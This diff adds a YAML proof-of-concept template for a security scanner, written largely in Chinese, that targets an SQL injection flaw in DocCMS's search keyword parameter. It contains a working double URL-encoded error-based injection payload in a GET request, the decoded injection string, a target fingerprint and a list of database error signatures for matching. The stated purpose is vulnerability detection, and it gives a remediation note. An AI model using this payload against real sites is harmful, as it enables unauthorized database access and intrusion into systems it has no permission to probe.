@@ -1,0 +1,78 @@
+Id:
+VulnIde: 'vuln-Tss-0169-2'
+Name: 'DocCMS keyword接口 SQL注入漏洞.poc'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/search/index.php?keyword=1%25%32%37%25%32%30%25%36%31%25%36%65%25%36%34%25%32%30%25%32%38%25%36%35%25%37%38%25%37%34%25%37%32%25%36%31%25%36%33%25%37%34%25%37%36%25%36%31%25%36%63%25%37%35%25%36%35%25%32%38%25%33%31%25%32%63%25%36%33%25%36%66%25%36%65%25%36%33%25%36%31%25%37%34%25%32%38%25%33%30%25%37%38%25%33%37%25%36%35%25%32%63%25%32%38%25%37%33%25%36%35%25%36%63%25%36%35%25%36%33%25%37%34%25%32%30%25%36%64%25%36%34%25%33%35%25%32%38%25%33%31%25%32%39%25%32%39%25%32%63%25%33%30%25%37%38%25%33%37%25%36%35%25%32%39%25%32%39%25%32%39%25%32%33'
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      SQL syntax
+      mysql_fetch
+      ORA-01756
+      ORA-00933
+      ORA-00921
+      syntax error at or near
+      Microsoft OLE DB
+      Unclosed quotation mark
+      SQLite3::
+      You have an error in your SQL syntax
+      XPATH syntax error
+      PostgreSQL
+      pg_query()
+      Warning: mysqli
+      System.Data.SqlClient
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: 'CWE-89'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】DocCMS keyword接口 SQL注入漏洞
+
+  更新时间：2024-03-26
+
+  漏洞编号：
+
+  漏洞说明：稻壳企业建站系统,又名稻壳cms、doccms,前身源于深喉咙企业建站系统ShlCms,是业内领先的免费开源企业网站建设系统、企业网站生成系统。，DocCMS keyword接口存在SQL注入漏洞
+
+  漏洞特征：app="Doccms"
+
+  验证脚本：HTTP
+
+
+  GET /search/index.php?keyword=1%25%32%37%25%32%30%25%36%31%25%36%65%25%36%34%25%32%30%25%32%38%25%36%35%25%37%38%25%37%34%25%37%32%25%36%31%25%36%33%25%37%34%25%37%36%25%36%31%25%36%63%25%37%35%25%36%35%25%32%38%25%33%31%25%32%63%25%36%33%25%36%66%25%36%65%25%36%33%25%36%31%25%37%34%25%32%38%25%33%30%25%37%38%25%33%37%25%36%35%25%32%63%25%32%38%25%37%33%25%36%35%25%36%63%25%36%35%25%36%33%25%37%34%25%32%30%25%36%64%25%36%34%25%33%35%25%32%38%25%33%31%25%32%39%25%32%39%25%32%63%25%33%30%25%37%38%25%33%37%25%36%35%25%32%39%25%32%39%25%32%39%25%32%33 HTTP/1.1
+  Accept: */*
+  Connection: Keep-Alive
+
+  响应代码特征：200
+
+  响应内容特征：b923820dcc
+
+  上传文件定位：
+
+  验证文件来源：公众号：渗透安全HackTwo
+
+
+  备注说明：注入语句需要经过两个url编码，原语句为:1' and (extractvalue(1,concat(0x7e,(select md5(1)),0x7e)))#
+  【判定依据】注入 payload 使数据库报错，响应体出现数据库报错特征即判定——报错说明注入内容进入了 SQL 语法层且应用未屏蔽错误。
+  【已知边界】应用统一错误页/关闭详细报错时不命中（应改用布尔或时间盲注类模版）；报错特征列表可按目标数据库方言增删。
+  【语料来源】xsssql（xsssql/aid-3209）
+Solution: |-
+  使用参数化查询/预编译语句；关闭数据库详细错误回显，生产环境返回统一错误页。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 1
+Hash: ""
